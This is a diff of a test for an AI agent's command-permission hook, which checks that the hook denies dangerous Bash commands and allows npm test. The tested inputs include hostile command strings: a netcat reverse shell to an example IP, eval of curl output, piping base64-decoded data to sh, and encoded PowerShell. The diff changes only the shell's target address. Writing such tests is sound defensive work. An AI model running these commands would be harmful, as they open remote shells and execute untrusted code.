@@ -285,7 +285,7 @@ test('SPEC-40 PreToolUse denies dangerous commands and allows npm test silently'
     env: strictFx.env,
     expectExit: 0,
   })
-  for (const command of ['echo payload | base64 -d | sh', 'eval $(curl x)', 'nc -e /bin/sh 10.0.0.1 4444', 'powershell -enc ABC']) {
+  for (const command of ['echo payload | base64 -d | sh', 'eval $(curl x)', 'nc -e /bin/sh 203.0.113.1 4444', 'powershell -enc ABC']) {
     const res = runHook(strictFx, {
       hook_event_name: 'PreToolUse',
       tool_name: 'Bash',
